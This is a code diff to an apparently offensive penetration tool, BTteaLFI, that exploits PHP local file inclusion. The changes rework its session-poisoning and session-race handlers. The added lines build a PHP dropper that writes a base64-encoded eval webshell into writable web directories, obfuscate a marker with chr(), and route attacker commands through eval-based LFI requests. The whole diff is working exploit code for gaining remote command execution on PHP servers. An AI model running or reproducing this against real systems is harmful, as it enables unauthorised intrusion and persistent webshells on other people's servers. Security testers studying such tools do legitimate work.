@@ -1,5 +1,5 @@
 # BTteaLFI
-# Copyright (C) 2024-2025 BTtea
+# Copyright (C) 2024-2027 BTtea
 #
 # This file is licensed under GPLv2. See LICENSE.txt for details.
 
@@ -40,20 +40,21 @@ class SessionNoCleanupHandler(BaseRceHandler):
                 f"extension, include() appends '{self.config.suffix_ext}'")
             return False
 
+        php_code = self._eval_stub()
+
         for func_name in self._get_available_exec_funcs():
             self._session_id = 'bttealfi' + random_string()
             self._session_file = self._lfi_path(
                 f'{self._save_path}/sess_{self._session_id}')
 
-            php_code = self._php_webshell(
-                self.prefix_marker, self.suffix_marker,
-                func_name, '$_SERVER["HTTP_X_C"]')
-
             if not self._upload_session(php_code):
                 continue
 
             test_marker = random_string()
-            output = self.execute(f'echo {test_marker}')
+            output = self._send_eval_lfi(
+                self._session_file,
+                f'echo {test_marker}',
+                func_name=func_name)
             if output and test_marker in output:
                 self._exec_func = func_name
                 self.logger.info(
@@ -69,14 +70,7 @@ class SessionNoCleanupHandler(BaseRceHandler):
     def execute(self, cmd):
         if not self._session_file:
             return None
-        resp = self._send_lfi(
-            self._session_file,
-            extra_headers={'X-C': cmd})
-        if resp == 'Q':
-            return 'Q'
-        if resp is None:
-            return None
-        return self._extract_output(resp.body)
+        return self._send_eval_lfi(self._session_file, cmd)
 
     def _upload_session(self, php_code):
         cfg = self.config
@@ -207,13 +201,11 @@ class SessionRaceHandler(BaseRceHandler):
                 shell_dirs.remove(self._save_path)
             shell_dirs.insert(0, self._save_path)
 
-        for func_name in self._get_available_exec_funcs():
-            webshell_code = self._php_webshell(
-                self.prefix_marker, self.suffix_marker,
-                func_name, '$_SERVER["HTTP_X_C"]')
-            webshell_b64 = base64.b64encode(
-                webshell_code.encode()).decode()
+        webshell_code = self._eval_stub()
+        webshell_b64 = base64.b64encode(
+            webshell_code.encode()).decode()
 
+        for func_name in self._get_available_exec_funcs():
             setup_marker = random_string()
 
             for shell_dir in shell_dirs:
@@ -224,14 +216,15 @@ class SessionRaceHandler(BaseRceHandler):
                     f'bttea_os_{random_string()}.php')
                 shell_path = f'{shell_dir}/{self._shell_name}'
                 self.logger.debug(
-                    f"writing webshell to {shell_path} via "
+                    f"writing eval stub to {shell_path} via "
                     f"session race ({func_name})")
 
+                marker_chr = self._php_chr(setup_marker)
                 dropper = (
                     f'<?php '
                     f'file_put_contents("{shell_path}",'
                     f'base64_decode("{webshell_b64}"));'
-                    f'echo "{setup_marker}";'
+                    f'echo {marker_chr};'
                     f'?>')
 
                 won = self._race_to_include(
@@ -250,7 +243,10 @@ class SessionRaceHandler(BaseRceHandler):
                 self._shell_real_path = shell_path
                 self._shell_path = self._lfi_path(shell_path)
                 test_marker = random_string()
-                output = self.execute(f'echo {test_marker}')
+                output = self._send_eval_lfi(
+                    self._shell_path,
+                    f'echo {test_marker}',
+                    func_name=func_name)
                 if output and test_marker in output:
                     self._exec_func = func_name
                     self.logger.info(
@@ -275,14 +271,7 @@ class SessionRaceHandler(BaseRceHandler):
     def execute(self, cmd):
         if not self._shell_path:
             return None
-        resp = self._send_lfi(
-            self._shell_path,
-            extra_headers={'X-C': cmd})
-        if resp == 'Q':
-            return 'Q'
-        if resp is None:
-            return None
-        return self._extract_output(resp.body)
+        return self._send_eval_lfi(self._shell_path, cmd)
 
     def _race_to_include(self, php_code, marker):
         read_only_flag = threading.Event()
